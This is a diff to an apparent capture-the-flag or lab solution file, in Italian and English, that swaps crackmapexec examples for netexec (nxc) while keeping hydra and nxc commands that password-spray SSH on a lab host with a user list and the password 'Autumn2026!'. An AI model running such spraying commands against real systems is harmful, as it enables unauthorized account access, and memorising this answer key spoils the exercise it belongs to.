@@ -184,10 +184,8 @@ solution:
     hydra -L users.txt -p 'Autumn2026!' ssh://10.66.73.10 -t 4 -f
     ```
 
-    **Con crackmapexec / netexec** (stesso principio, output pulito):
+    **Con netexec (nxc)** (stesso principio, output pulito):
     ```
-    crackmapexec ssh 10.66.73.10 -u users.txt -p 'Autumn2026!' --continue-on-success
-    # oppure la versione mantenuta:
     nxc ssh 10.66.73.10 -u users.txt -p 'Autumn2026!'
     ```
 
@@ -268,10 +266,8 @@ solution:
     hydra -L users.txt -p 'Autumn2026!' ssh://10.66.73.10 -t 4 -f
     ```
 
-    **With crackmapexec / netexec** (same idea, clean output):
+    **With netexec (nxc)** (same idea, clean output):
     ```
-    crackmapexec ssh 10.66.73.10 -u users.txt -p 'Autumn2026!' --continue-on-success
-    # or the maintained fork:
     nxc ssh 10.66.73.10 -u users.txt -p 'Autumn2026!'
     ```
 
